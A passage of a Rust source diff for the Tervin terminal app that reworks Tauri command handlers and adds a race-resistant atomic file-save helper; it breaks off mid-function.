     state: State<'_, Arc<AppState>>,
     limit: Option<usize>,
-) -> Result<Vec<block_engine::run::SealedRun>> {
+) -> Result<Vec<crate::ledger::Drawn>> {
     // Two hundred is the same order as the Blocks list and for the same reason: it is
     // more than anybody scrolls in one sitting and small enough that the read is not felt.
     let limit = limit.unwrap_or(200).min(1000);
     let store = state.store.clone();
-    blocking(move || store.recent_runs(limit).map_err(CommandError::from)).await
+    blocking(move || crate::ledger::recent(&store, limit).map_err(CommandError::from)).await
 }
 
 /// Walk the whole ledger and report whether its seals still agree.
@@ -4949,8 +10520,9 @@ pub async fn ledger_recent(
 /// **Tamper-evident, and not signed.** Nothing built on this may describe the result as a
 /// signature or the ledger as proof against a determined local attacker: anything that
 /// can write the database can recompute the whole chain. What an intact result means is
-/// that the file has not been edited by something that did not know how — which is the
-/// realistic threat to a local file, and is a real thing to be able to say.
+/// that every row present agrees with the one before it, so an edit inside the chain by
+/// something that did not recompute it is named. Rows removed from the end are named
+/// against the end the ledger recorded, which anything that can write the file can rewrite.
 ///
 /// On the blocking pool because it reads every row: a ledger is small per row and
 /// unbounded in length, and this is the one operation that cannot be paged.
@@ -5015,7 +10587,7 @@ pub async fn notification_settings(
 
 /// Record which notifications the user wants.
 ///
-/// Takes all three together rather than one switch at a time, because they are stored as
+/// Takes all four together rather than one switch at a time, because they are stored as
 /// one row: a per-switch command would read, modify and write, and two of them racing
 /// would lose one of the answers.
 #[tauri::command]
@@ -5031,19 +10603,35 @@ pub async fn notification_settings_save(
 
 #[tauri::command]
 pub async fn history_set_retention(state: State<'_, Arc<AppState>>, days: u32) -> Result<usize> {
+    set_history_retention(state.inner().clone(), days).await
+}
+
+/// The body of [`history_set_retention`].
+pub async fn set_history_retention(state: Arc<AppState>, days: u32) -> Result<usize> {
     // A year is the ceiling: beyond that the setting is indistinguishable from "keep
     // everything", which `0` already says more clearly.
     let days = days.min(365);
-    state
-        .store
-        .kv_set(crate::state::RETENTION_KEY, &days.to_string())
-        .map_err(CommandError::from)?;
-
-    if days == 0 {
-        return Ok(0);
-    }
-    let store = state.store.clone();
-    blocking(move || store.prune_events(days).map_err(CommandError::from)).await
+    // Both writes off the worker, which a locked database would otherwise hold past a hook's
+    // five seconds (#499).
+    blocking(move || {
+        state
+            .store
+            .kv_set(crate::state::RETENTION_KEY, &days.to_string())
+            .map_err(CommandError::from)?;
+        if days == 0 {
+            return Ok(0);
+        }
+        // A held session keeps its record however quiet it has been: the window draws and
+        // ends it from its row (#355).
+        let pruned = state
+            .handoff_snapshots
+            .prune(&state.store, days, &state.threads)
+            .map_err(CommandError::from);
+        state.launches.forget_packets(&state.store);
+        state.arenas.forget_packets(&state.store);
+        pruned
+    })
+    .await
 }
 
 #[tauri::command]
@@ -5079,10 +10667,20 @@ pub async fn thread_stop(
     thread_id: String,
 ) -> Result<WorktreeOutcome> {
     let id = ThreadId::from_external(thread_id);
-    let runtime = state.threads.write().remove(&id);
-    if let Some(runtime) = runtime {
-        let _ = runtime.session.shutdown().await;
+    let _verdict = state.verdicts.lock().await;
+    // A Thread the person stopped is not offered back after a restart. Cleared first, and a
+    // failure only logged, so a busy database never leaves a Stop half done.
+    {
+        let store = state.store.clone();
+        let id = id.clone();
+        if let Err(e) = blocking(move || Ok(store.set_thread_launch(&id, None)?)).await {
+            tracing::warn!(
+                "a stopped Thread's launch record was not cleared: {}",
+                e.message
+            );
+        }
     }
+    crate::work::stop_before_retirement(crate::work::verdict_host(&state), &id).await?;
     state.rules.clear_task_grants(&id);
 
     // After the shutdown, not before: git counts what is on disk, and a process still
@@ -5091,7 +10689,12 @@ pub async fn thread_stop(
         return Ok(WorktreeOutcome::None);
     };
     let git = state.git.clone();
-    let outcome = blocking(move || Ok(retire_worktree(&git, &worktree))).await?;
+    let board = state.work.clone();
+    let retiring = id.clone();
+    let outcome = blocking(move || {
+        crate::work::retire_unowned_worktree(&board, &git, &worktree, Some(&retiring))
+    })
+    .await?;
     if !matches!(outcome, WorktreeOutcome::Kept { .. }) {
         state.worktrees.write().remove(&id);
     }
@@ -5106,6 +10709,9 @@ pub struct ShellEnvironment {
     pub integration: Vec<IntegrationStatus>,
     pub aliases: ShellAliases,
     pub project_root: String,
+    /// What the board calls this project: `project_root` with its links resolved. A window
+    /// sends it back with a Task, so one filed after a switch is refused.
+    pub project_key: String,
     pub home: Option<String>,
     pub notices: Vec<String>,
     /// The shell there is no completion driver for, when the user runs one.
@@ -5127,11 +10733,19 @@ pub struct ShellEnvironment {
     /// The version this build was compiled as, for Settings → About.
     ///
     /// Carried on the environment rather than by a command of its own because it is
-    /// the same kind of fact as everything else here — a standing statement about this
-    /// build — and because the screen that shows it already reads this response. It is
-    /// also half of what the update check compares, and a user weighing that check's
-    /// answer deserves to see this half without turning the check on.
+    /// the same kind of fact as everything else here, a standing statement about this
+    /// build, and because the screen that shows it already reads this response. What it
+    /// answers is "which build am I running", which somebody who compiled this tree
+    /// themselves has no other way to ask.
     pub version: String,
+}
+
+/// Whether the daemon answers now (spec 016 E7). Read-only, on a connection of its own:
+/// [`crate::state::probe_daemon`]. A window that owns its own PTYs answers `no_daemon`.
+#[tauri::command]
+pub async fn daemon_status(state: State<'_, Arc<AppState>>) -> Result<crate::state::DaemonStatus> {
+    let shared = state.inner().clone();
+    blocking(move || Ok(shared.terminals.daemon_status())).await
 }
 
 #[tauri::command]
@@ -5155,6 +10769,7 @@ pub async fn environment(state: State<'_, Arc<AppState>>) -> Result<ShellEnviron
             shell: Shell::from_env(),
             integration,
             aliases: crate::aliases_snapshot(),
+            project_key: crate::work::project_key(Path::new(&project_root)),
             project_root,
             home: dirs::home_dir().map(|p| p.display().to_string()),
             notices: app.startup_notices.read().clone(),
@@ -5169,89 +10784,7 @@ pub async fn environment(state: State<'_, Arc<AppState>>) -> Result<ShellEnviron
     .await
 }
 
-// ============================================================ onboarding
-
-/// What Tervin observed on this machine, for the import step of first run.
-///
-/// Expensive by nature: it probes every agent, asks the login shell for its aliases,
-/// stats a search path, and asks tmux and zellij what they are holding. So it is asked
-/// once, by the screen that shows it, and everything after the probe runs on the
-/// blocking pool.
-///
-/// It reports only what it found. A source that is not on this machine is absent from
-/// the response rather than present and empty, and no field is a count — see
-/// [`crate::onboarding`] for why the shape is the enforcement.
-#[tauri::command]
-pub async fn onboarding_survey(state: State<'_, Arc<AppState>>) -> Result<onboarding::Survey> {
-    let discovered = discover_agents(state.inner()).await;
-    let index = state.files.snapshot();
-    let shell_dir = tervin_core::paths::shell_dir();
-
-    blocking(move || {
-        let home = dirs::home_dir();
-        Ok(onboarding::survey(onboarding::SurveyInputs {
-            home: home.as_deref(),
-            shell_dir: &shell_dir,
-            discovered: &discovered,
-            index_root: walked_root(&index),
-            index_truncated: index.truncated,
-        }))
-    })
-    .await
-}
-
-/// The root the project index walked, or `None` because it has not walked one yet.
-///
-/// `FileIndex` answers with `Snapshot::default()` — an empty root, `truncated: false` —
-/// until the walk `AppState::new` spawns finishes, and first run is the launch where
-/// that walk is longest: a profile with no `last_project_root` gets whatever
-/// `default_project_root` picks, and step 2 is reachable while it is still going.
-/// Handing that snapshot over as `Some` produced a "Project" row with an empty line in
-/// it and a `truncated: false` claiming the index held the whole tree, which is the
-/// empty row the survey's shape exists to make impossible.
-fn walked_root(index: &file_index::Snapshot) -> Option<&std::path::Path> {
-    (!index.root.as_os_str().is_empty()).then_some(index.root.as_path())
-}
-
-/// Apply exactly what the user left ticked on the second step of first run.
-///
-/// The only command in the flow that writes anything. The survey reads, the steps
-/// navigate, and the checklist is a list of offers — so this takes the accepted items
-/// themselves rather than a token meaning "what you found", and re-reading the machine
-/// here would be applying something nobody was shown.
-///
-/// Every item comes back with the file it landed in or the reason it did not land, and
-/// nothing that was not accepted is opened at all. See [`crate::onboarding::apply`].
-#[tauri::command]
-pub async fn onboarding_apply(
-    state: State<'_, Arc<AppState>>,
-    choices: onboarding::Choices,
-) -> Result<onboarding::ApplyReport> {
-    let store = state.store.clone();
-    let profiles = state.profiles.read().clone();
-
-    let applied = blocking(move || {
-        Ok(onboarding::apply(onboarding::ApplyInputs {
-            choices: &choices,
-            profiles: &profiles,
-            profiles_path: &ProfileConfig::path(),
-            store: &store,
-            store_path: &tervin_core::paths::workspace_db(),
-        }))
-    })
-    .await?;
-
-    // In force now rather than at the next launch: a profile written to `agents.toml`
-    // and missing from the picker is indistinguishable from an import that did nothing.
-    if let Some(profiles) = applied.profiles {
-        *state.profiles.write() = profiles;
-    }
-
-    Ok(onboarding::ApplyReport {
-        items: applied.items,
-        settings_path: tervin_core::paths::abbreviate(&tervin_core::paths::workspace_db()),
-    })
-}
+// ============================================================ connections
 
 /// What Tervin could learn about reaching one SSH host.
 ///
@@ -5298,8 +10831,8 @@ pub async fn ssh_key_status() -> Result<Vec<(String, session_manager::KeyStatus)
 
 /// Everything Tervin can attach a pane to.
 ///
-/// Blocking: it reads `~/.ssh/config`, probes `/dev`, and shells out to tmux and
-/// zellij, so it runs on the blocking pool rather than the async runtime.
+/// Blocking: it reads `~/.ssh/config` and shells out to tmux, so it runs on the
+/// blocking pool rather than the async runtime.
 #[tauri::command]
 pub async fn connections() -> Result<session_manager::Connections> {
     blocking(move || Ok(session_manager::Connections::discover())).await
@@ -5307,8 +10840,8 @@ pub async fn connections() -> Result<session_manager::Connections> {
 
 /// Resolve a session into the command that opens it, without running it.
 ///
-/// Separate from `pty_spawn` so the UI can show exactly what will run — an SSH
-/// host, a tmux attach, a serial device — before anything starts.
+/// Separate from `pty_spawn` so the UI can show exactly what will run, an SSH
+/// host or a tmux attach, before anything starts.
 #[tauri::command]
 pub async fn connection_launch_spec(
     kind: session_manager::SessionKind,
@@ -5492,107 +11025,6 @@ pub fn sftp_capability() -> tervin_core::CapabilityLevel {
     crate::connection_profiles::sftp_capability()
 }
 
-// ============================================================ zellij
-
-/// The command line one zellij verb becomes, for the gate to read.
-///
-/// Rendered rather than composed in the window, and that is the whole reason this
-/// crosses IPC at all: `session_manager::zellij::args_for` builds the argv
-/// [`zellij_action`] spawns, and [`session_manager::zellij::command_line`] is that same
-/// vector written out. A second rendering in TypeScript would be a second answer to
-/// "what is about to run", and the one a person approves has to be the first.
-///
-/// Synchronous and cheap: it formats a string and starts nothing.
-#[tauri::command]
-pub fn zellij_action_line(session: String, verb: session_manager::zellij::Verb) -> String {
-    session_manager::zellij::command_line(&session, &verb)
-}
-
-/// Run one zellij verb against one session.
-///
-/// **Deliberately ungated here**, exactly as [`pty_write`] is: this is the actuator, and
-/// the decision belongs where it is made. The palette puts [`zellij_action_line`]'s line
-/// through `rules_evaluate` — `ActionContext::user`, so `enforceable` is true and a
-/// denial actually denies — and only an allow reaches this command. A second gate on
-/// this side would either ask the same question twice or, worse, become the only one
-/// anybody maintains while the sentence a user actually read came from the other.
-///
-/// It does not put a row in the audit, and this sentence used to say it did.
-/// [`evaluate_action`] writes for a command Tervin will submit into a pane — a trigger's
-/// or a `.tervin/` step's, which become Blocks and then ledger rows — and this route
-/// submits nothing of the kind, so it asks as [`Asker::Person`] and a line the shipped
-/// rules allow leaves no record anywhere. A line that *is* held is recorded by
-/// [`resolve_request`] when somebody answers it. `tests::zellij_gate` holds both halves.
-///
-/// The session is the one the focused pane is attached to, which is what makes this a
-/// user's action on their own session rather than a way to reach any session on the
-/// machine: the window has no other source for the name.
-#[tauri::command]
-pub async fn zellij_action(session: String, verb: session_manager::zellij::Verb) -> Result<String> {
-    blocking(move || {
-        session_manager::zellij::run(&tervin_core::binaries::locate("zellij"), &session, &verb)
-            // zellij's own sentence, carried whole — "Session 'x' not found." beats
-            // anything this layer could say about the same failure.
-            .map_err(|e| CommandError::new("zellij", e))
-    })
-    .await
-}
-
-/// The tabs a session has, in tab order.
-///
-/// A read, and ungated for the same reason `zellij list-sessions` is: it starts nothing
-/// and changes nothing, and the palette needs the names to be able to *offer* going to
-/// one. What is gated is the going.
-#[tauri::command]
-pub async fn zellij_query_tabs(session: String) -> Result<Vec<String>> {
-    blocking(move || {
-        let names = session_manager::zellij::run(
-            &tervin_core::binaries::locate("zellij"),
-            &session,
-            &session_manager::zellij::Verb::QueryTabNames,
-        )
-        .map_err(|e| CommandError::new("zellij", e))?;
-        // One name per line, as 0.44.3 writes them. Empty lines are dropped rather than
-        // carried as tabs with no name: zellij names every tab, so a blank line is the
-        // trailing newline and not a tab a `go-to-tab-name` could ever reach.
-        Ok(names
-            .lines()
-            .map(str::trim)
-            .filter(|name| !name.is_empty())
-            .map(str::to_string)
-            .collect())
-    })
-    .await
-}
-
-/// Read a zellij layout file the user picked, as a pane tree.
-///
-/// The only zellij route on this list that never touches zellij: a layout is a KDL file
-/// that arrives with a clone, and importing one is reading geometry rather than running
-/// anything. So this command works on a machine with no zellij installed at all, which
-/// is why it is not conditioned on [`connections`]' zellij capability — that answer is
-/// about a *session*, and there is no session here.
-///
-/// The whole read is `session_manager::zellij_layout`'s: the size cap, the mapping, the
-/// notes and every refusal sentence, so the file the window imports is read exactly the
-/// way that crate's tests read it and there is no second reader to disagree. A refusal
-/// comes back as a command error carrying that crate's sentence unchanged — it names the
-/// file, says what stopped the import and ends "Nothing was imported.", which is the
-/// whole of what the panel shows.
-///
-/// On the blocking pool because it is a stat and a read of a file that may be on a slow
-/// disk, which is `theme_import`'s reason for the same.
-#[tauri::command]
-pub async fn zellij_layout_import(
-    path: String,
-) -> Result<session_manager::zellij_layout::LayoutImport> {
-    blocking(move || {
-        session_manager::zellij_layout::import(Path::new(&path))
-            .map_err(|refusal| CommandError::new("not_a_layout", refusal))
-    })
-    .await
-}
-
 #[tauri::command]
 pub async fn shell_integration_install(shell: Shell) -> Result<shell_integration::InstallOutcome> {
     let dir = tervin_core::paths::shell_dir();
@@ -5602,125 +11034,6 @@ pub async fn shell_integration_install(shell: Shell) -> Result<shell_integration
 #[tauri::command]
 pub async fn shell_integration_uninstall(shell: Shell) -> Result<bool> {
     blocking(move || shell_integration::uninstall(shell).map_err(CommandError::from)).await
-}
-
-/// What installing the hook on the far side of a live pane would do, and the bytes
-/// that would do it.
-///
-/// Both halves cross, and they are different kinds of text. `install_script` is
-/// what runs, and it is what the sheet shows for consent — paths, the fence, the
-/// hook, and the sentence saying nothing else on that host is read or changed.
-/// `install_text` is what Tervin types into the pane: the same script carried as
-/// one encoded line, because the prompt it is handed to belongs to a shell nobody
-/// here has identified. `shell_integration::remote::carried` is where that choice
-/// is argued, and `the_line_typed_into_a_pane_decodes_to_the_script_that_was_shown`
-/// is what stops the two from ever describing different installs.
-#[derive(Debug, Serialize)]
-pub struct RemoteIntegrationPlan {
-    pub shell: Shell,
-    /// Where the hook lands, with `$HOME` left for the remote to expand.
-    pub script_path: String,
-    /// The startup file the loader goes into. For bash this names a choice
-    /// between three files rather than one path, in those words.
-    pub rc_path: String,
-    /// The install, as `sh` — the text shown before anything is sent.
-    pub install_script: String,
-    /// The exact reverse, as `sh`.
-    pub uninstall_script: String,
-    /// The bytes typed into the pane to run the install there, newline included.
-    pub install_text: String,
-    /// The bytes typed into the pane to take it back off.
-    pub uninstall_text: String,
-    /// Where this shell's hook already is, on **this** machine.
-    ///
-    /// Nothing about the remote, and never sent to one. A second shell started
-    /// at a pane's own prompt — `zsh`, `exec bash`, `nix-shell` — is running on
-    /// this disk, under this process's `TERM_PROGRAM`, so there is nothing to
-    /// install: the whole repair is to read the file the pane's first shell
-    /// already read.
-    pub local_script_path: String,
-    /// The line that reads it, or `None` for a shell that takes no line.
-    ///
-    /// `None` is nushell and nushell alone, for the reason
-    /// `nushell_is_never_offered_a_line_it_cannot_guard` gives: `source`
-    /// resolves while parsing, so a line naming a file is a startup error rather
-    /// than a no-op if the file has moved. A nested nushell is also the one that
-    /// keeps forming Blocks without the hook — see
-    /// `Shell::hook_reaches_a_nested_shell` — so there is nothing being withheld
-    /// here that anybody needs.
-    pub local_loader: Option<String>,
-    /// What still has to be true before the hook this install writes will load.
-    ///
-    /// The other half of the install, and the half that used to go unsaid: writing
-    /// the file is not the capability. Generated by `remote::RemotePlan` beside the
-    /// loader it describes rather than written into the sheet, so the sentence and
-    /// the mechanism cannot drift apart.
-    pub marker_requirement: String,
-}
-
-/// Where a remote install is being offered, as the pane's own event named it.
-///
-/// Only the two the offer is ever raised for. It decides which startup file the
-/// install writes — `docker exec -it api bash` reads `$HOME/.bashrc` and none of the
-/// login files an `ssh` bash reads — and which of the two true sentences about the
-/// marker is shown.
-#[derive(Debug, Clone, Copy, PartialEq, Eq, serde::Deserialize)]
-#[serde(rename_all = "snake_case")]
-pub enum RemoteDestination {
-    Ssh,
-    Container,
-}
-
-impl RemoteDestination {
-    fn entry(self) -> shell_integration::remote::RemoteEntry {
-        use shell_integration::remote::RemoteEntry;
-        match self {
-            // `ssh host` runs the far side's shell as a login shell.
-            Self::Ssh => RemoteEntry::Login,
-            // `docker exec -it api bash` runs it interactive and non-login.
-            Self::Container => RemoteEntry::Interactive,
-        }
-    }
-}
-
-/// Render the remote install for one shell. Nothing here connects or writes.
-///
-/// Synchronous and free of I/O: `remote::plan` reads no file and contacts no host,
-/// which is the property that lets a sheet render the whole install before the user
-/// has agreed to any of it.
-///
-/// `destination` is what the pane said it was handed to. `None` is the Settings row,
-/// which is showing the *uninstall* for an answer already recorded and has no live
-/// pane to ask — and there `Login` is the right default because it is what an SSH
-/// host, the only destination whose answer outlives its pane, was installed as.
-#[tauri::command]
-pub fn remote_integration_plan(
-    shell: Shell,
-    destination: Option<RemoteDestination>,
-) -> RemoteIntegrationPlan {
-    let entry = destination.map_or(shell_integration::remote::RemoteEntry::Login, |d| d.entry());
-    let plan = shell_integration::remote::plan(shell, entry);
-    // Where `write_all_scripts` put the hook at startup, which is the same
-    // directory injection reads from — so a line built here names a file that is
-    // already on disk rather than one this command would have to write.
-    let local_script = tervin_core::paths::shell_dir().join(shell.script_name());
-    RemoteIntegrationPlan {
-        shell,
-        script_path: plan.script_path().to_string(),
-        rc_path: plan.rc_path().to_string(),
-        install_script: plan.install_script(),
-        uninstall_script: plan.uninstall_script(),
-        install_text: plan.install_command(),
-        uninstall_text: plan.uninstall_command(),
-        local_script_path: local_script.display().to_string(),
-        marker_requirement: plan.marker_requirement(),
-        local_loader: match shell.mechanism() {
-            shell_integration::InstallMechanism::SourceLine => {
-                Some(shell.source_line(&local_script))
-            }
-            shell_integration::InstallMechanism::VendorAutoload => None,
-        },
-    }
 }
 
 /// Re-read aliases, for the settings pane's refresh action.
@@ -5826,10 +11139,11 @@ pub async fn shell_complete(
 
 /// Where the user's answer about `--help` parsing is kept.
 ///
-/// Written by the Settings toggle in `SettingsPanel.tsx`, which spells the key the same
-/// way — there is no shared source for it across the two languages, so the pair is held
-/// together by `the_help_parsing_setting_is_off_until_it_is_stored` here and by the
-/// Settings test on the other side.
+/// Written by the Settings toggle in `ui/src/surfaces/settings/terminal.tsx`, which reads
+/// the key through `api.HELP_PARSING_KEY` and spells it the same way. There is no shared
+/// source for it across the two languages, so the pair is held together by
+/// `the_help_parsing_setting_is_off_until_it_is_stored` here and by the Settings test on
+/// the other side.
 ///
 /// Absent means off, and nothing writes a default row at startup. That keeps "off" and
 /// "never asked" the same behaviour while leaving them distinguishable in the database,
@@ -5959,6 +11273,26 @@ pub async fn command_history(
             .collect())
     })
     .await
+}
+
+/// One command line for what the person described, from the model endpoint they chose (#566).
+///
+/// What is sent is the description typed into the box and a fixed instruction asking for one
+/// line, and nothing else: no directory, no history, no scrollback. Only a model endpoint is
+/// asked, never an agent that could act on the words, and the line comes back to be filled at
+/// the prompt by the window, which types it without a Return. Nothing here writes to a pane.
+#[tauri::command]
+pub async fn propose_command_line(
+    state: State<'_, Arc<AppState>>,
+    runtime_id: String,
+    description: String,
+) -> Result<String> {
+    let runtime = state.agents.read().get(&runtime_id).ok_or_else(|| {
+        CommandError::new("unknown_runtime", format!("no runtime called {runtime_id}"))
+    })?;
+    agent_runtime::local::propose_command_line(runtime.as_ref(), &description)
+        .await
+        .map_err(|e| CommandError::new("propose_command_line", e))
 }
 
 /// A directory offered for `cd`, with why it ranked where it did.
@@ -6594,36 +11928,539 @@ pub fn write_project_text(
         ));
     }
 
-    // Beside it, so the rename cannot cross a filesystem and quietly become a copy —
-    // the same reason `plan_save` writes this way. A half-written source file is worse
-    // than an unchanged one: the compiler, the shell and the agent reading it next all
-    // see whatever the interrupted write left.
-    let temp = target.with_extension("tervin-tmp");
-    std::fs::write(&temp, text.as_bytes())
-        .map_err(|e| CommandError::new("write_failed", format!("{}: {e}", temp.display())))?;
-
+    // A half-written source file is worse than an unchanged one: the compiler, the
+    // shell and the agent reading it next all see whatever the interrupted write left.
+    //
     // The mode goes with the contents. A rename replaces the file with the temporary
     // one, and a temporary one is created at whatever the umask allows — so without
     // this, saving a `755` hook or an `executable.sh` from the panel would silently
     // drop its execute bit and the next run of it would fail as "permission denied"
     // with nothing on screen having said an edit changed that.
-    if let Err(e) = std::fs::set_permissions(&temp, meta.permissions()) {
-        let _ = std::fs::remove_file(&temp);
-        return Err(CommandError::new(
-            "write_failed",
-            format!("{}: {e}", temp.display()),
-        ));
-    }
-
-    std::fs::rename(&temp, &target).map_err(|e| {
-        let _ = std::fs::remove_file(&temp);
-        CommandError::new("write_failed", format!("{}: {e}", target.display()))
-    })?;
+    replace_beside(
+        &target,
+        text,
+        Some(meta.permissions()),
+        Some(expected.as_bytes()),
+        &|dir, _| inside_project(dir, project_root, thread_worktrees),
+    )?;
 
     Ok(WrittenFile {
         path: target.display().to_string(),
         bytes: text.len() as u64,
     })
+}
+
+/// Replace `target` with `text` atomically, by way of a temporary file beside it that
+/// nothing else could have put there, in the directory the caller checked and no other.
+///
+/// Beside it, so the rename cannot cross a filesystem and quietly become a copy. The
+/// temporary name is [`crate::work::temp_path`]'s and the open is exclusive, for the
+/// reason that function gives: a name derived from the target's was one a repository
+/// could commit a symlink at, and writing through it put the user's save into whatever
+/// file the link chose. `permissions` are set on the open handle, so they reach the file
+/// this call created and nothing a path could be swapped for.
+///
+/// Four saves of project text come here: a project file, a plan, a notebook and a Spec.
+/// The destination need not exist, since a Spec save restores a deleted file: nothing
+/// here opens or reads it, and the rename makes it.
+///
+/// **The directory is held, and asked where it is.** An exclusive create protects the
+/// last name in a path and none of the ones before it: between the caller's check and
+/// this write, `src` can be renamed away and a link to somewhere else left in its place,
+/// and both the create and the rename would follow it. So the parent is opened once,
+/// the kernel is asked for that open directory's real path, `inside` decides on that
+/// answer, and the create and the rename are then relative to the descriptor. A swap
+/// before the open is seen by `inside`; a swap after it moves a name and not the
+/// directory this holds.
+///
+/// **What that holds against, and what it does not.** It holds against what a
+/// repository can contain: a link, `..`, a link swapped in for a directory. It does not
+/// stop a process running as the same user from renaming the held directory itself to
+/// somewhere else while the save is in flight, because a descriptor keeps a directory
+/// and not the place it is in, and no second look at a path closes that: it moves the
+/// gap. So the kernel is asked again, once, after the rename. That is a sample and not a
+/// watch: a directory moved out and back between the two samples is not detected, and
+/// the save reports success. A directory found outside on the second sample is answered
+/// with a refusal, and with the file that had the name before the save put back over what
+/// the save wrote: it was given a second name in the held directory just before the rename,
+/// a hard link, and is renamed back (#246). Where there was no file, or the link could not
+/// be made, the destination name is unlinked instead, by name, so a competing process that
+/// renamed the new file first leaves it where it put it; any error from either is in the
+/// refusal, which says which happened. That is detection after the fact, of a process that
+/// could already write to both places.
+///
+/// **`expected` makes it a compare-and-replace, for a caller that read the file first**
+/// (#246). What has the name is read again through the held directory just before the
+/// rename, and a save over a file that is no longer what the caller was shown is refused
+/// with `changed_on_disk` and writes nothing. The window from that read to the rename is
+/// left: a rename does not depend on what it replaces. `None` keeps a save that has no
+/// such expectation as it was.
+///
+/// `inside` is handed both the kernel's name for the held directory and that directory's
+/// own `fstat`, taken on the descriptor the writes go through. A caller that decides by
+/// location reads the name; one that decides by identity reads the `fstat`, because the
+/// name is reusable and can reach another directory by the time it is read
+/// (pane-and-file-writes review round 3, finding 2).
+///
+/// macOS and Linux only. Anywhere else there is no way to ask where an open directory
+/// is, and the save is refused rather than made by path.
+pub(crate) fn replace_beside(
+    target: &Path,
+    text: &str,
+    permissions: Option<std::fs::Permissions>,
+    expected: Option<&[u8]>,
+    inside: &dyn Fn(&Path, &std::fs::Metadata) -> bool,
+) -> Result<()> {
+    replace_beside_after(target, text, permissions, expected, inside, |_| {})
+}
+
+/// What a save expects to find under the name it writes.
+#[derive(Clone, Copy)]
+pub(crate) enum Expected<'a> {
+    /// Nothing is compared: [`replace_beside`] with `None`.
+    Anything,
+    /// No file: a save that read nothing only creates, and is refused as `already_exists`
+    /// rather than replacing a file it never saw (#673).
+    Absent,
+    /// The bytes the caller read: [`replace_beside`] with `Some`.
+    Text(&'a [u8]),
+}
+
+/// [`replace_beside`], with [`Expected::Absent`] as well.
+pub(crate) fn write_beside(
+    target: &Path,
+    text: &str,
+    expected: Expected<'_>,
+    inside: &dyn Fn(&Path, &std::fs::Metadata) -> bool,
+) -> Result<()> {
+    write_beside_after(target, text, None, expected, inside, |_| {})
+}
+
+fn replace_beside_after(
+    target: &Path,
+    text: &str,
+    permissions: Option<std::fs::Permissions>,
+    expected: Option<&[u8]>,
+    inside: &dyn Fn(&Path, &std::fs::Metadata) -> bool,
+    interference: impl FnOnce(&Path),
+) -> Result<()> {
+    let expected = expected.map_or(Expected::Anything, Expected::Text);
+    write_beside_after(target, text, permissions, expected, inside, interference)
+}
+
+/// [`replace_beside`], with `interference` run where another process could act: after
+/// every check the caller made and before the directory is opened. A race cannot be
+/// scheduled, so the tests stand in this gap instead.
+///
+/// It is handed the temporary file's path, the name this save is about to create, so a
+/// test can put a link at that exact name first. That is the only way to show the create
+/// is exclusive: a link planted at any other name proves only that the name was avoided.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+fn write_beside_after(
+    target: &Path,
+    text: &str,
+    permissions: Option<std::fs::Permissions>,
+    expected: Expected<'_>,
+    inside: &dyn Fn(&Path, &std::fs::Metadata) -> bool,
+    interference: impl FnOnce(&Path),
+) -> Result<()> {
+    use std::io::{Read, Write};
+    use std::os::fd::{AsRawFd, FromRawFd, OwnedFd};
+    use std::os::unix::ffi::OsStrExt;
+
+    let failed = |e: std::io::Error, at: &Path| {
+        CommandError::new("write_failed", format!("{}: {e}", at.display()))
+    };
+    let c_string = |name: &std::ffi::OsStr| {
+        std::ffi::CString::new(name.as_bytes()).map_err(|e| failed(e.into(), target))
+    };
+    let parent = target.parent().unwrap_or(Path::new("."));
+    let name = target.file_name().unwrap_or_default();
+    let temp_name = crate::work::temp_path(Path::new(""), &name.to_string_lossy());
+    let temp = parent.join(&temp_name);
+    let (parent_c, name_c, temp_c) = (
+        c_string(parent.as_os_str())?,
+        c_string(name)?,
+        c_string(temp_name.as_os_str())?,
+    );
+
+    interference(&temp);
+
+    let moved = |detail: String| {
+        CommandError::new(
+            "write_failed",
+            format!(
+                "{} is no longer the directory Tervin checked: {detail}. Nothing was written.",
+                parent.display()
+            ),
+        )
+    };
+    let dir = open_directory(None, &parent_c).map_err(|e| moved(e.to_string()))?;
+    // Once: a descriptor's device and inode do not change while it is held.
+    let held = dir
+        .try_clone()
+        .and_then(|dir| std::fs::File::from(dir).metadata())
+        .map_err(|e| moved(e.to_string()))?;
+    let real = held_directory_path(&dir).map_err(|e| moved(e.to_string()))?;
+    if !inside(&real, &held) {
+        return Err(moved(format!("it is now {}", real.display())));
+    }
+
+    // The mode `create_new` asks for, so the umask decides as it did before.
+    const MODE: libc::c_uint = 0o666;
+    // SAFETY: `dir` is open and `temp_c` is a NUL-terminated string that outlives the
+    // call; `O_CREAT` reads the mode argument and one is passed.
+    let fd = retrying(|| unsafe {
+        libc::openat(
+            dir.as_raw_fd(),
+            temp_c.as_ptr(),
+            libc::O_WRONLY | libc::O_CREAT | libc::O_EXCL | libc::O_NOFOLLOW | libc::O_CLOEXEC,
+            MODE,
+        )
+    })
+    .map_err(|e| failed(e, &temp))?;
+    // SAFETY: `fd` was returned by the `openat` above and nothing else owns it.
+    let mut file = std::fs::File::from(unsafe { OwnedFd::from_raw_fd(fd) });
+    let written = permissions
+        .map_or(Ok(()), |p| file.set_permissions(p))
+        .and_then(|()| file.write_all(text.as_bytes()))
+        // Before the rename, so a crash between the two cannot leave the name pointing
+        // at a file that is present and empty.
+        .and_then(|()| file.sync_all());
+    drop(file);
+
+    // Asked before the rename, because afterwards there is no telling: whether a file
+    // had this name is half of the sentence owed if the directory turns out to have
+    // left. Only "no such file" counts as nothing there; an answer that could not be
+    // had is not one.
+    let mut unread = std::mem::MaybeUninit::<libc::stat>::uninit();
+    // SAFETY: `dir` is open, `name_c` is a NUL-terminated string that outlives the call,
+    // and `unread` is room for the one `stat` the call may write, which is never read.
+    let replaces = retrying(|| unsafe {
+        libc::fstatat(
+            dir.as_raw_fd(),
+            name_c.as_ptr(),
+            unread.as_mut_ptr(),
+            libc::AT_SYMLINK_NOFOLLOW,
+        )
+    })
+    .map_or_else(|e| e.kind() != std::io::ErrorKind::NotFound, |_| true);
+
+    // **Compare, then replace (#246).** A caller that read the file hands over what it read,
+    // and what has the name now is read again through the held directory, as late as this:
+    // another program's save landing after the caller's check is refused rather than
+    // replaced. The window left is from this read to the `renameat` below, which no
+    // rename can close; a rename is not conditional on what it replaces.
+    let changed = match (&written, expected) {
+        (Ok(()), Expected::Text(expected)) => {
+            // SAFETY: `dir` is open and `name_c` is a NUL-terminated string that outlives
+            // the call.
+            let now = retrying(|| unsafe {
+                libc::openat(
+                    dir.as_raw_fd(),
+                    name_c.as_ptr(),
+                    libc::O_RDONLY | libc::O_NOFOLLOW | libc::O_NONBLOCK | libc::O_CLOEXEC,
+                )
+            })
+            .and_then(|fd| {
+                // SAFETY: `fd` was returned by the `openat` above and nothing else owns it.
